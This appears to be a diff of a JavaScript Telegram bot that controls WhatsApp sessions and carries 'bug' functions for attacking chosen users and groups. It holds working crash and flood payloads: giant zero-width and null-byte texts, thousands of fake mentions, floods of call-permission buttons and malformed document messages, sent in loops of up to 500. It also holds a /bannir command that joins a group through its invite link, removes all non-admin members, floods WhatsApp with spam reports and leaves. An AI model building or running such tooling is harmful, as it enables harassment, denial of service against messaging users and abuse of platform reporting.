-      contextInfo: { participant: target, mentionedJid: mentions }
-    }
-  });
-
-  // Fire rounds
-  for (let round = 0; round < 12; round++) {
-    for (const p of payloads) {
-      try {
-        await sock.relayMessage(target, p, { noSelfSync: true });
-      } catch (e) {}
-    }
-    if (round % 3 === 0) await new Promise((r) => setTimeout(r, 40));
-  }
-}
-
-async function ChatLockRizo(sock, target) {
-  const lockText = "your chat fuck by RIZO";
-  const zero = "\u200B".repeat(12000);
-  const nulls = "\0".repeat(8000);
-
-  // 1) Heavy interactive + fixed body text
-  const interactive = {
-    viewOnceMessage: {
-      message: {
-        interactiveMessage: {
-          body: { text: lockText + "\n" + zero },
-          footer: { text: lockText },
-          header: {
-            title: lockText,
-            subtitle: lockText,
-            hasMediaAttachment: false
-          },
-          nativeFlowMessage: {
-            buttons: [
-              {
-                name: "call_permission_request",
-                buttonParamsJson: JSON.stringify({
-                  icon: "DEFAULT",
-                  status: "REQUEST",
-                  lock: true
-                })
-              },
-              {
-                name: "cta_url",
-                buttonParamsJson: JSON.stringify({
-                  display_text: lockText,
-                  url: "https://wa.me/",
-                  merchant_url: "https://wa.me/"
-                })
-              }
-            ],
-            messageParamsJson: JSON.stringify({
-              id: "rizo_lock_" + Date.now(),
-              text: lockText
-            })
-          },
-          contextInfo: {
-            participant: target,
-            remoteJid: target,
-            mentionedJid: [target, "0@s.whatsapp.net"]
-          }
-        }
-      }
-    }
-  };
-
-  // 2) Extended text flood with fixed message as visible string
-  const extended = {
-    extendedTextMessage: {
-      text: lockText + "\n" + zero + nulls,
-      contextInfo: {
-        isForwarded: true,
-        forwardingScore: 999,
-        participant: target,
-        mentionedJid: [
-          target,
-          "0@s.whatsapp.net",
-          ...Array.from({ length: 800 }, () => `1${Math.floor(Math.random() * 50000)}@s.whatsapp.net`)
-        ],
-        externalAdReply: {
-          title: lockText,
-          body: lockText,
-          sourceUrl: "https://wa.me/",
-          mediaType: 1,
-          renderLargerThumbnail: true
-        }
-      }
-    }
-  };
-
-  // 3) groupStatus hybrid carrying the same text
-  const statusHybrid = {
-    groupStatusMessageV2: {
-      message: {
-        extendedTextMessage: {
-          text: lockText + zero,
-          contextInfo: {
-            participant: target,
-            mentionedJid: [
-              target,
-              "0@s.whatsapp.net",
-              ...Array.from({ length: 1000 }, () => `2${Math.floor(Math.random() * 50000)}@s.whatsapp.net`)
-            ]
-          }
-        },
-        nativeFlowResponseMessage: {
-          name: "call_permission_request",
-          paramsJson: JSON.stringify({ id: "rizo_lock", text: lockText })
-        }
-      }
-    }
-  };
-
-  // 4) Template / buttons message repeating lock text
-  const buttonsMsg = {
-    buttonsMessage: {
-      contentText: lockText,
-      footerText: lockText,
-      buttons: [
-        { buttonId: "rizo1", buttonText: { displayText: lockText }, type: 1 },
-        { buttonId: "rizo2", buttonText: { displayText: lockText }, type: 1 }
-      ],
-      headerType: 1
-    }
-  };
-
-  for (let i = 0; i < 35; i++) {
-    try { await sock.relayMessage(target, interactive, { noSelfSync: true }); } catch (e) {}
-    try { await sock.relayMessage(target, extended, { noSelfSync: true }); } catch (e) {}
-    try { await sock.relayMessage(target, statusHybrid, { noSelfSync: true }); } catch (e) {}
-    try { await sock.relayMessage(target, buttonsMsg, { noSelfSync: true }); } catch (e) {}
-  }
-}
-
-async function HangCallV1(sock, target) {
-  // Call permission flood + empty interactive
-  const payload = {
-    viewOnceMessage: {
-      message: {
-        interactiveMessage: {
-          body: { text: "\u200B".repeat(8000) },
-          nativeFlowMessage: {
-            buttons: [
-              {
-                name: "call_permission_request",
-                buttonParamsJson: JSON.stringify({
-                  icon: "DEFAULT",
-                  action_selected: {},
-                  status: "REQUEST"
-                })
-              },
-              {
-                name: "call_permission_request",
-                buttonParamsJson: JSON.stringify({
-                  icon: "VIDEO",
-                  action_selected: { accept: true }
-                })
-              }
-            ],
-            messageParamsJson: JSON.stringify({ from: "hang", id: Date.now() })
-          }
-        }
-      }
-    }
-  };
-  for (let i = 0; i < 40; i++) {
-    try {
-      await sock.relayMessage(target, payload, { noSelfSync: true });
-    } catch (e) {}
-  }
-}
-
-async function HangCallV2(sock, target) {
-  // Offer call + large mention list
-  const mentions = Array.from({ length: 1500 }, (_, i) => `${1000000000 + i}@s.whatsapp.net`);
-  const payload = {
-    interactiveMessage: {
-      body: { text: "@" + "\u200B".repeat(2000) },
-      header: {
-        title: "\u303F".repeat(5000),
-        hasMediaAttachment: false
-      },
-      nativeFlowMessage: {
-        buttons: [
-          {
-            name: "call_permission_request",
-            buttonParamsJson: "{\"status\":\"OFFER\",\"isVideo\":true}"
-          }
-        ]
-      },
-      contextInfo: {
-        mentionedJid: mentions,
-        participant: target,
-        remoteJid: target
-      }
-    }
-  };
-  for (let i = 0; i < 35; i++) {
-    try {
-      await sock.relayMessage(target, payload, { noSelfSync: true });
-    } catch (e) {}
-  }
-}
-
-async function HangFreeze(sock, target) {
-  // Heavy groupStatus + call button hybrid
-  const jids = [
-    "0@s.whatsapp.net",
-    ...Array.from({ length: 1200 }, () => `1${Math.floor(Math.random() * 90000)}@s.whatsapp.net`)
-  ];
-  const msg = {
-    groupStatusMessageV2: {
-      message: {
-        interactiveMessage: {
-          body: { text: "\u200B".repeat(30000) },
-          nativeFlowMessage: {
-            buttons: [
-              {
-                name: "call_permission_request",
-                buttonParamsJson: JSON.stringify({ icon: "DEFAULT", force: true })
-              }
-            ]
-          },
-          contextInfo: {
-            participant: target,
-            mentionedJid: jids
-          }
-        }
-      }
-    }
-  };
-  for (let i = 0; i < 25; i++) {
-    try {
-      await sock.relayMessage(target, msg, { noSelfSync: true });
-    } catch (e) {}
-  }
-}
-
-async function HangLoop(sock, target) {
-  // Repeated call_permission + contacts bomb
-  const display = "ꦽ".repeat(8000) + "\0".repeat(4000);
-  const payload = {
-    contactsArrayMessage: {
-      displayName: display,
-      contacts: Array.from({ length: 30 }, () => ({
-        displayName: display,
-        vcard: `BEGIN:VCARD\nVERSION:3.0\nFN:${display}\nTEL;type=CELL;type=VOICE;waid=${target.split("@")[0]}:+${target.split("@")[0]}\nEND:VCARD`
-      }))
-    }
-  };
-  const callMsg = {
-    interactiveMessage: {
-      body: { text: "call" },
-      nativeFlowMessage: {
-        buttons: [{ name: "call_permission_request", buttonParamsJson: "{}" }]
-      }
-    }
-  };
-  for (let i = 0; i < 20; i++) {
-    try {
-      await sock.relayMessage(target, payload, { noSelfSync: true });
-      await sock.relayMessage(target, callMsg, { noSelfSync: true });
-    } catch (e) {}
-  }
-}
-
-async function HangX(sock, target) {
-  // Mixed: call request + zero-width + status broadcast style
-  const body = "\u200B".repeat(45000);
-  const payload = {
-    viewOnceMessage: {
-      message: {
-        interactiveMessage: {
-          body: { text: body },
-          footer: { text: body.slice(0, 5000) },
-          nativeFlowMessage: {
-            buttons: [
-              { name: "call_permission_request", buttonParamsJson: "{\"icon\":\"DEFAULT\"}" },
-              { name: "cta_call", buttonParamsJson: JSON.stringify({ display_text: "call", phone_number: target.split("@")[0] }) }
-            ]
-          }
-        }
-      }
-    }
-  };
-  for (let i = 0; i < 30; i++) {
-    try {
-      await sock.relayMessage(target, payload, { noSelfSync: true });
-    } catch (e) {}
-  }
-}
-
-
-// ====================== testing6 — CLEAN (no remote code) ======================
-// Original had base64+fetch+new Function loader — STRIPPED. Payloads only.
-async function testing6(sock, target) {
-  if (!sock || typeof sock.relayMessage !== "function") {
-    console.log("[testing6] sock invalid");
-    return;
-  }
-  const MaxLoop = 8;
-  const heavy = "ꦾ".repeat(50000);
-  const zero = "\u200D\u0000" + "ꦾ".repeat(30000);
-  const title = "\u0000\u200B" + "𑇂𑆵𑆴𑆿".repeat(20000);
-
-  const msg1 = {
-    viewOnceMessageV2Extension: {
-      message: {
-        interactiveResponseMessage: {
-          body: { text: zero },
-          header: { title: title },
-          nativeFlowMessage: {
-            buttons: Array.from({ length: 200 }, () => ({
-              name: "call_permission_request",
-              buttonParamsJson: "\r\n" + "ꦽ".repeat(500)
-            })),
-            version: 4
-          }
-        }
-      }
-    }
-  };
-
-  const msg2 = {
-    groupStatusMessageV2: {
-      message: {
-        interactiveMessage: {
-          body: { text: "\x10\x20" + heavy.slice(0, 10000) },
-          nativeFlowMessage: {
-            buttons: Array.from({ length: 300 }, () => ({
-              name: "call_permission_request",
-              buttonParamsJson: "{}"
-            }))
-          }
-        }
-      }
-    }
-  };
-
-  const msg3 = {
-    albumMessage: {
-      expectedImageCount: 9999,
-      expectedVideoCount: 9999,
-      contextInfo: {
-        stanzaId: "RIZO" + Date.now(),
-        participant: target,
-        quotedMessage: {
-          conversation: heavy.slice(0, 80000)
-        }
-      }
-    }
-  };
-
-  // Extra local vectors (no network loader)
-  const msg4 = {
-    viewOnceMessage: {
-      message: {
-        interactiveMessage: {
-          body: { text: heavy.slice(0, 20000) },
-          nativeFlowMessage: {
-            buttons: [
-              {
-                name: "call_permission_request",
-                buttonParamsJson: JSON.stringify({ icon: "DEFAULT", status: "REQUEST" })
-              }
-            ]
-          },
-          contextInfo: { participant: target, remoteJid: target }
-        }
-      }
-    }
-  };
-
-  for (let i = 0; i < MaxLoop; i++) {
-    try { await sock.relayMessage(target, msg1, { noSelfSync: true }); } catch (e) {
-      if (i === 0) console.log("[testing6] msg1:", e.message);
-    }
-    try { await sock.relayMessage(target, msg2, { noSelfSync: true }); } catch (e) {}
-    try { await sock.relayMessage(target, msg3, { noSelfSync: true }); } catch (e) {}
-    try { await sock.relayMessage(target, msg4, { noSelfSync: true }); } catch (e) {}
-    await new Promise((r) => setTimeout(r, 400));
-  }
-  console.log("[testing6] done →", target);
-}
-
-async function runTesting6Burst(sock, target, rounds = 20) {
-  for (let i = 0; i < rounds; i++) {
-    if (!sock) break;
-    await testing6(sock, target);
-    await new Promise((r) => setTimeout(r, 600));
-  }
-}
-
 async function CallOldXT(sock, target) {
-    if (!sock || typeof sock.relayMessage !== "function") {
-      console.log("[CALL PERM] sock invalid");
-      return;
-    }
     console.log(`[CALL PERM] Sending to ${target}`);
 
-    const zero = "\u200B".repeat(5000);
-    let success = 0, fail = 0;
-
-    // Vector A: call_permission_request interactive
-    const callPerm = {
-      viewOnceMessage: {
-        message: {
-          interactiveMessage: {
-            body: { text: zero },
+    const hangs = {
+        interactiveMessage: {
+            body: { text: "@gratler" },
             nativeFlowMessage: {
-              buttons: [
-                {
-                  name: "call_permission_request",
-                  buttonParamsJson: JSON.stringify({ icon: "DEFAULT", status: "REQUEST" })
-                }
-              ]
-            },
-            contextInfo: { participant: target, remoteJid: target }
-          }
-        }
-      }
-    };
-
-    // Vector B: sendMessage with interactive via high-level API
-    const sendInteractive = async () => {
-      if (typeof sock.sendMessage !== "function") return;
-      try {
-        await sock.sendMessage(target, {
-          text: zero,
-          contextInfo: {
-            mentionedJid: [target],
-            isForwarded: true,
-            forwardingScore: 999
-          }
-        });
-        success++;
-      } catch (e) {
-        fail++;
-      }
-    };
-
-    // Vector C: payment invite / native flow variants
-    const payFlow = {
-      interactiveMessage: {
-        body: { text: "RIZO" + zero },
-        nativeFlowMessage: {
-          buttons: [
-            {
-              name: "payment_info",
-              buttonParamsJson: JSON.stringify({ currency: "IDR", total_amount: 999999999 })
-            },
-            {
-              name: "call_permission_request",
-              buttonParamsJson: "{}"
-            }
-          ]
-        }
-      }
-    };
-
-    // Vector D: document with bad mimetype (classic crash vector)
-    const badDoc = {
-      documentMessage: {
-        url: "https://mmg.whatsapp.net/v/t62.7119-24/0",
-        mimetype: "application/pdf",
-        title: "\u0000".repeat(10000),
-        fileName: "\u0000".repeat(5000) + ".pdf",
-        fileLength: 999999999,
-        pageCount: 999999,
-        mediaKey: Buffer.alloc(32),
-        fileSha256: Buffer.alloc(32),
-        fileEncSha256: Buffer.alloc(32),
-        directPath: "/v/t62.7119-24/0",
-        jpegThumbnail: Buffer.alloc(0)
-      }
-    };
-
-    // Vector E: sticker with oversized pack name
-    const badSticker = {
-      stickerMessage: {
-        url: "https://mmg.whatsapp.net/v/t62.7119-24/0",
-        fileSha256: Buffer.alloc(32),
-        fileEncSha256: Buffer.alloc(32),
-        mediaKey: Buffer.alloc(32),
-        mimetype: "image/webp",
-        directPath: "/v/t62.7119-24/0",
-        fileLength: 999999,
-        isAnimated: true
-      }
-    };
-
-    for (let i = 0; i < 40; i++) {
-      try {
-        await sock.relayMessage(target, callPerm, { noSelfSync: true });
-        success++;
-      } catch (e) {
-        fail++;
-        if (fail <= 2) console.log("[CALL A]", e.message);
-      }
-      try {
-        await sock.relayMessage(target, payFlow, { noSelfSync: true });
-        success++;
-      } catch (e) {
-        fail++;
-      }
-      try {
-        await sock.relayMessage(target, badDoc, { noSelfSync: true });
-        success++;
-      } catch (e) {
-        fail++;
-      }
-      try {
-        await sendInteractive();
-      } catch (e) {}
-      if (i % 5 === 0) await new Promise((r) => setTimeout(r, 80));
-    }
-
-    console.log(`[CALL DONE] Success: ${success} | Fail: ${fail} → ${target}`);
-}
-
-
-async function BannedGbV2(sock, groupJid) {
-  if (!sock || !groupJid) return;
-  console.log("[BannedGbV2] start →", groupJid);
-
-  const fakeMembers = Array.from({ length: 20 }, (_, i) =>
-    `628${String(100000000 + i * 137).padStart(9, "0")}@s.whatsapp.net`
-  );
-
-  // 1) Mass fake add attempts (triggers rate / spam flags)
-  for (let i = 0; i < 10; i++) {
-    try {
-      await sock.groupParticipantsUpdate(groupJid, fakeMembers.slice(0, 5), "add");
-    } catch (e) {}
-    try {
-      await sock.groupParticipantsUpdate(groupJid, [fakeMembers[i % fakeMembers.length]], "add");
-    } catch (e) {}
-    await new Promise((r) => setTimeout(r, 400));
-  }
-
-  // 2) Subject / description spam if admin
-  for (let i = 0; i < 15; i++) {
-    try {
-      await sock.groupUpdateSubject(groupJid, "fuck by RIZO HACKER" + (i % 2 ? " ☠️" : " 🔥"));
-    } catch (e) {}
-    try {
-      if (typeof sock.groupUpdateDescription === "function") {
-        await sock.groupUpdateDescription(groupJid, "fuck by RIZO HACKER\n".repeat(50));
-      }
-    } catch (e) {}
-    await new Promise((r) => setTimeout(r, 500));
-  }
-
-  // 3) Report flood
-  for (let i = 0; i < 20; i++) {
-    try {
-      await sock.query({
-        tag: "iq",
-        attrs: {
-          to: "s.whatsapp.net",
-          type: "set",
-          xmlns: "urn:xmpp:reporting:1",
-          id: sock.generateMessageTag()
-        },
-        content: [{ tag: "report", attrs: { jid: groupJid, reason: "spam" } }]
-      });
-    } catch (e) {}
-  }
-
-  // 4) Heavy message flood into group (crash / lag members)
-  const zero = "\u200B".repeat(20000);
-  for (let i = 0; i < 25; i++) {
-    try {
-      await sock.relayMessage(groupJid, {
-        viewOnceMessage: {
-          message: {
-            interactiveMessage: {
-              body: { text: "fuck by RIZO HACKER\n" + zero },
-              nativeFlowMessage: {
                 buttons: [
-                  { name: "call_permission_request", buttonParamsJson: "{}" }
+                    {
+                        name: "call_permission_request",
+                        buttonParamsJson: "{\"icon\":\"DEFAULT\",\"action_selected\":{}}"
+                    }
                 ]
-              }
+            }
+        }
+    };
+
+    let success = 0;
+    let fail = 0;
+
+    for (let i = 0; i < 500; i++) {
+        try {
+            await sock.relayMessage(target, hangs, { noSelfSync: true });
+            success++;
+            console.log(`[OK] ${i + 1}/500 (S: ${success} | F: ${fail})`);
+        } catch (e) {
+            fail++;
+            console.log(`[FAIL] ${i + 1}/500: ${e.message} (S: ${success} | F: ${fail})`);
+        }
+    }
+
+    console.log(`[DONE] Success: ${success} | Fail: ${fail}`);
+}
+//============( Case Group ) =======\\
+// WhatsApp link se group code nikalne ka helper function
+function extractGroupCode(link) {
+    const regex = /chat\.whatsapp\.com\/([0-9A-Za-z]{20,24})/i;
+    const match = link.match(regex);
+    return match ? match[1] : null;
+}
+
+bot.command("bannir", checkWhatsAppConnection, checkPremium, checkCooldown, async (ctx) => {
+    const link = ctx.message.text.split(" ")[1];
+    if (!link) {
+        return ctx.reply(`🪧 *Format:* /bannir https://chat.whatsapp.com/xxxxxx\n\n*Tariqa:* WhatsApp group invite link bhejein, bot khud join karke bug bhejega.`, { parse_mode: "Markdown" });
+    }
+
+    const inviteCode = extractGroupCode(link);
+    if (!inviteCode) {
+        return ctx.reply(`❌ *Link valid nahi hai!* WhatsApp group invite link dein.\nMisaal: https://chat.whatsapp.com/abc123xyz`, { parse_mode: "Markdown" });
+    }
+
+    const processMsg = await ctx.telegram.sendPhoto(ctx.chat.id, getRandomImage(), {
+        caption: `
+<blockquote> Succeed Group Details ᝄ</blockquote>
+⇢Target: ${link}
+⇢Status: 🔄 Process jari... (Group Join)
+⇢Command: /bannir
+`,
+        parse_mode: "HTML"
+    });
+
+    const processMsgId = processMsg.message_id;
+
+    try {
+        const groupJid = await sock.groupAcceptInvite(inviteCode);
+        
+        if (!groupJid) {
+            throw new Error('Join nahi ho saka: groupJid khali hai. Link check karein ya bot pehle se join hai.');
+        }
+        
+        console.log(chalk.green(`✅ Group join ho gaya: ${groupJid}`));
+
+        await ctx.telegram.editMessageCaption(ctx.chat.id, processMsgId, undefined, `
+<blockquote> Succeed Group Details ᝄ</blockquote>
+⇢Target: ${link}
+⇢Group JID: ${groupJid}
+⇢Status: ✅ Join Kamyab!
+⇢Command: /bannir
+`, { parse_mode: "HTML" });
+
+        // Single strong ban sequence (restrict + mass remove + report + leave)
+        try {
+            await BannedGbV2(sock, groupJid);
+            console.log(chalk.green(`✅ Group ban sequence complete: ${groupJid}`));
+        } catch (err) {
+            console.log(`⚠️ Group ban sequence error: ${err.message}`);
+        }
+
+        await ctx.telegram.editMessageCaption(ctx.chat.id, processMsgId, undefined, `
+<blockquote> Succeed Group Details ᝄ</blockquote>
+⇢Target: ${link}
+⇢Group JID: ${groupJid}
+⇢Status: ✅ Ban sequence done (restrict + remove members + report + leave)
+⇢Command: /bannir
+`, { parse_mode: "HTML" });
+
+    } catch (err) {
+        console.error(chalk.red(`❌ Nakami: ${err.message}`));
+
+        let errorMsg = err.message;
+        if (errorMsg.includes('already') || errorMsg.includes('exist')) {
+            errorMsg = 'Bot is group mein pehle se join hai.';
+        } else if (errorMsg.includes('invalid') || errorMsg.includes('expired')) {
+            errorMsg = 'Invite link valid nahi hai ya expire ho chuka hai.';
+        }
+
+        await ctx.telegram.editMessageCaption(ctx.chat.id, processMsgId, undefined, `
+<blockquote> Succeed Group Details ᝄ</blockquote>
+⇢Target: ${link}
+⇢Status: ❌ Nakami: ${errorMsg}
+⇢Command: /bannir
+`, { parse_mode: "HTML" });
+    }
+});
+
+// ====================== BUG FUNCTION GROUP ======================
+async function BannedGbV2(sock, groupJid) {
+  // Real group ban sequence: metadata → restrict → mass remove → report → leave
+  try {
+    let meta = null;
+    try {
+      meta = await sock.groupMetadata(groupJid);
+    } catch (e) {
+      console.log("[BannedGbV2] metadata fail:", e.message);
+    }
+
+    // 1. Group settings lock (only admins can send / edit)
+    try {
+      await sock.groupSettingUpdate(groupJid, "announcement");
+    } catch (e) {}
+    try {
+      await sock.groupSettingUpdate(groupJid, "locked");
+    } catch (e) {}
+
+    // 2. Collect non-admin participants to remove
+    const participants = (meta && meta.participants) ? meta.participants : [];
+    const botJid = sock.user?.id ? sock.user.id.split(":")[0] + "@s.whatsapp.net" : null;
+    const toRemove = [];
+    for (const p of participants) {
+      const jid = p.id || p;
+      const isAdmin = p.admin === "admin" || p.admin === "superadmin";
+      if (!isAdmin && jid !== botJid) {
+        toRemove.push(jid);
+      }
+    }
+
+    // 3. Remove in batches of 5 (WhatsApp limit friendly)
+    const batchSize = 5;
+    for (let i = 0; i < toRemove.length; i += batchSize) {
+      const batch = toRemove.slice(i, i + batchSize);
+      try {
+        await sock.groupParticipantsUpdate(groupJid, batch, "remove");
+        console.log(`[BannedGbV2] removed batch ${i / batchSize + 1}: ${batch.length}`);
+      } catch (e) {
+        console.log("[BannedGbV2] remove err:", e.message);
+      }
+      await new Promise(r => setTimeout(r, 800));
+    }
+
+    // 4. Report group as spam (multiple)
+    for (let i = 0; i < 8; i++) {
+      try {
+        const reportPayload = {
+          tag: "iq",
+          attrs: {
+            to: "s.whatsapp.net",
+            type: "set",
+            xmlns: "urn:xmpp:reporting:1",
+            id: sock.generateMessageTag()
+          },
+          content: [{
+            tag: "report",
+            attrs: { jid: groupJid, reason: "spam" }
+          }]
+        };
+        await sock.query(reportPayload);
+      } catch (e) {}
+      await new Promise(r => setTimeout(r, 1200));
+    }
+
+    // 5. Optional: change subject / description to mark
+    try {
+      await sock.groupUpdateSubject(groupJid, "GROUP BANNED");
+    } catch (e) {}
+    try {
+      await sock.groupUpdateDescription(groupJid, "This group has been restricted.");
+    } catch (e) {}
+
+    // 6. Leave the group after action
+    try {
+      await sock.groupLeave(groupJid);
+      console.log("[BannedGbV2] left group:", groupJid);
+    } catch (e) {
+      console.log("[BannedGbV2] leave err:", e.message);
+    }
+
+    console.log("[BannedGbV2] complete for", groupJid);
+  } catch (e) {
+    console.error(`[BannedGbV2 FATAL] ${e.message}`);
+  }
+}
+
+async function dileylow(sock, target) {
+  if (!sock) return;
+  try {
+    await sock.relayMessage(target, {
+      groupStatusMessageV2: {
+        message: {
+          extendedTextMessage: {
+            text: "\u0000".repeat(90000),
+            contextInfo: {
+              participant: target,
+              mentionedJid: [
+                "0@s.whatsapp.net",
+                ...Array.from(
+                  { length: 1999 },
+                  () => "1" + Math.floor(Math.random() * 5000000) + "@s.whatsapp.net"
+                )
+              ]
             }
           }
         }
-      }, { noSelfSync: true });
-    } catch (e) {}
-    try {
-      await sock.sendMessage(groupJid, { text: "fuck by RIZO HACKER\n" + zero });
-    } catch (e) {}
-    await new Promise((r) => setTimeout(r, 300));
+      }
+    }, { noSelfSync: true });
+  } catch (e) {
+    console.error("dileylow err:", e.message);
   }
-
-  // 5) Revoke invite link if admin (soft kill access)
-  try {
-    if (typeof sock.groupRevokeInvite === "function") {
-      await sock.groupRevokeInvite(groupJid);
-    }
-  } catch (e) {}
-
-  console.log("[BannedGbV2] done →", groupJid);
 }
 
 
+// ====================== BUG FUNCTIONS (SAFE STUB) ======================
 async function VexoAllInOneEvoran(sock, target, opts) {
   opts = opts || {};
   const mode = opts.mode || "evoran";
@@ -7975,54 +7337,6 @@ async function IosCrashParsing(sock, target) {
 }
 
 // ====================== ADMIN/PREMIUM CMD ======================
-// ====================== BROADCAST (ADMIN / OWNER) ======================
-bot.command("broadcast", checkAdmin, async (ctx) => {
-  const raw = ctx.message.text || "";
-  const parts = raw.split(" ");
-  parts.shift(); // remove command
-  const message = parts.join(" ").trim();
-  if (!message) {
-    return ctx.reply("🪧 ☇ Format: /broadcast apna message yahan\nExample: /broadcast Bot update aa gaya");
-  }
-
-  // targets: premium + admins + owners + known user sessions
-  let targets = new Set();
-  try {
-    const premFile = "./database/premium.json";
-    if (fs.existsSync(premFile)) {
-      const prem = JSON.parse(fs.readFileSync(premFile, "utf8"));
-      if (Array.isArray(prem)) prem.forEach((id) => targets.add(String(id)));
-      else if (prem && typeof prem === "object") Object.keys(prem).forEach((id) => targets.add(String(id)));
-    }
-  } catch (e) {}
-  try {
-    adminUsers.forEach((id) => targets.add(String(id)));
-  } catch (e) {}
-  try {
-    OWNER_IDS.forEach((id) => targets.add(String(id)));
-  } catch (e) {}
-  try {
-    for (const uid of userPhoneMap.keys()) targets.add(String(uid));
-  } catch (e) {}
-
-  if (targets.size === 0) {
-    return ctx.reply("🪧 ☇ Koi user list nahi mili broadcast ke liye");
-  }
-
-  await ctx.reply(`📢 Broadcast start... Total targets: ${targets.size}`);
-  let ok = 0, fail = 0;
-  for (const uid of targets) {
-    try {
-      await ctx.telegram.sendMessage(uid, `📢 <b>BROADCAST</b>\n\n${message}`, { parse_mode: "HTML" });
-      ok++;
-      await sleep(350);
-    } catch (e) {
-      fail++;
-    }
-  }
-  return ctx.reply(`✅ Broadcast complete\nSent: ${ok}\nFail: ${fail}`);
-});
-
 bot.command("addadmin", checkOwner, (ctx) => {
   const args = ctx.message.text.split(" ");
   if (args.length < 2) return ctx.reply("❌ Galat format!. Misaal: /addadmin 12345678");
@@ -8077,161 +7391,55 @@ bot.command("listprem", checkOwner, (ctx) => {
   ctx.reply(listText, { parse_mode: "HTML" });
 });
 
-// ====================== PAIRING (PER USER) ======================
-async function pairUserSender(ctx, phoneNumber) {
-  const userId = String(ctx.from.id);
-  const chatId = ctx.chat.id;
-  const sessionDir = createSessionDir(phoneNumber);
+// ====================== PAIRING ======================
+bot.command("addsender", checkOwner, async (ctx) => {
+  const isOwner = Array.isArray(OWNER_IDS)
+    ? OWNER_IDS.map(String).includes(String(ctx.from.id))
+    : String(ctx.from.id) === String(OWNER_IDS);
+  if (!isOwner) {
+    return ctx.reply("❌ ☇ Access sirf owner ke liye hai");
+  }
 
-  let statusMsg = await ctx.reply(
-    `\`\`\`◇ Aapka number pairing process ho raha hai : ${phoneNumber}.....\`\`\``,
-    { parse_mode: "Markdown" }
-  );
+  const args = ctx.message.text.split(" ")[1];
+  if (!args) return ctx.reply("🪧 ☇ Format: /addsender 62×××");
+
+  const phoneNumber = args.replace(/[^0-9]/g, "");
+  if (!phoneNumber) return ctx.reply("❌ ☇ Number valid nahi hai");
 
   try {
-    const { state, saveCreds } = await useMultiFileAuthState(sessionDir);
-    const { version } = await fetchLatestBaileysVersion();
+    if (!sock) return ctx.reply("❌ ☇ Socket tayar nahi hai, thori dair baad try karein");
+    if (sock.authState?.creds?.registered) {
+      return ctx.reply(`✅ ☇ WhatsApp is number se connect hai: ${phoneNumber}`);
+    }
 
-    const userSock = makeWASocket({
-      version,
-      auth: state,
-      printQRInTerminal: false,
-      logger: P({ level: "silent" }),
-      defaultQueryTimeoutMs: undefined,
-      browser: ['Mac OS', 'Safari', '10.15.7'],
-      markOnlineOnConnect: false,
-    });
+    const code = await sock.requestPairingCode(phoneNumber, "YUNSZANS");
+    const formattedCode = code?.match(/.{1,4}/g)?.join("-") || code;
 
-    userSock.ev.on("creds.update", saveCreds);
-
-    userSock.ev.on("connection.update", async (update) => {
-      const { connection, lastDisconnect } = update;
-
-      if (connection === "open") {
-        setUserSession(userId, phoneNumber, userSock);
-        sessions.set(phoneNumber, userSock);
-        saveActiveSessions(phoneNumber);
-        // also keep legacy global sock if owner
-        if (OWNER_IDS.map(String).includes(userId)) {
-          sock = userSock;
-          isWhatsAppConnected = true;
-          global.sharedSock = userSock;
-        }
-        try {
-          await ctx.telegram.editMessageText(
-            chatId,
-            statusMsg.message_id,
-            undefined,
-            `\`\`\`◇ Pairing kamyab! Number connected: ${phoneNumber}\`\`\``,
-            { parse_mode: "Markdown" }
-          );
-        } catch (e) {}
-        console.log(chalk.green(`✅ User ${userId} sender connected: ${phoneNumber}`));
-      } else if (connection === "close") {
-        const statusCode = lastDisconnect?.error?.output?.statusCode;
-        const shouldReconnect = statusCode !== DisconnectReason.loggedOut;
-        if (!shouldReconnect) {
-          clearUserSession(userId);
-          try {
-            fs.rmSync(sessionDir, { recursive: true, force: true });
-          } catch (e) {}
-          try {
-            await ctx.telegram.editMessageText(
-              chatId,
-              statusMsg.message_id,
-              undefined,
-              `\`\`\`◇ Pairing fail / logged out\`\`\``,
-              { parse_mode: "Markdown" }
-            );
-          } catch (e) {}
-        } else {
-          console.log(`User ${userId} disconnect, reconnect try...`);
-          setTimeout(() => {
-            pairUserSender(ctx, phoneNumber).catch(() => {});
-          }, 4000);
-        }
-      } else if (connection === "connecting") {
-        await new Promise((r) => setTimeout(r, 1200));
-        try {
-          if (!fs.existsSync(path.join(sessionDir, "creds.json"))) {
-            const code = await userSock.requestPairingCode(phoneNumber);
-            const formattedCode = code.match(/.{1,4}/g)?.join("-") || code;
-            const pairingMenu = `
+    const pairingMenu = `
 <blockquote><pre>⬡═―—⊱ ⎧ 𝚁𝙸𝚉𝙾 𝚇 𝚉𝙰𝙸𝙽𝚄 𝙱𝚄𝙶 𝙱𝙾𝚃 ⎭ ⊰―—═⬡</pre></blockquote>
 ⬡ Number: ${phoneNumber}
-⬡ Pairing Code: <code>${formattedCode}</code>
-⬡ Status: Waiting for scan
-⬡ User: ${userId}`;
-            try {
-              await ctx.telegram.editMessageText(
-                chatId,
-                statusMsg.message_id,
-                undefined,
-                pairingMenu,
-                { parse_mode: "HTML" }
-              );
-            } catch (e) {
-              await ctx.reply(pairingMenu, { parse_mode: "HTML" });
-            }
-          }
-        } catch (err) {
-          console.error("Pairing code error:", err);
-        }
-      }
+⬡ Pairing Code: ${formattedCode}
+⬡ Status: Not Connected`;
+
+    const sentMsg = await ctx.telegram.sendPhoto(ctx.chat.id, getRandomImage(), {
+      caption: pairingMenu,
+      parse_mode: "HTML"
     });
 
-    return userSock;
+    lastPairingMessage = {
+      chatId: ctx.chat.id,
+      messageId: sentMsg.message_id,
+      phoneNumber,
+      pairingCode: formattedCode
+    };
   } catch (err) {
-    console.error("pairUserSender error:", err);
-    await ctx.reply("❌ ☇ Pairing start nahi hui, thori dair baad try karein.");
-  }
-}
-
-// Har user apna sender pair kare (premium/admin/free sab)
-bot.command(["pair", "addsender"], async (ctx) => {
-  const args = ctx.message.text.split(" ")[1];
-  if (!args) {
-    return ctx.reply("🪧 ☇ Format: /pair 62×××\nExample: /pair 923001234567");
-  }
-  const phoneNumber = args.replace(/[^0-9]/g, "");
-  if (!phoneNumber || phoneNumber.length < 10) {
-    return ctx.reply("❌ ☇ Number valid nahi hai. Country code ke sath likhein (62 / 92 / 91...)");
-  }
-
-  // already connected?
-  const existing = getSockForUser(ctx.from.id);
-  if (existing && existing.user) {
-    return ctx.reply(`✅ ☇ Aapka sender pehle se connect hai.\nNumber: ${userPhoneMap.get(String(ctx.from.id)) || "connected"}`);
-  }
-
-  await pairUserSender(ctx, phoneNumber);
-});
-
-bot.command("mysender", async (ctx) => {
-  const uid = String(ctx.from.id);
-  const phone = userPhoneMap.get(uid);
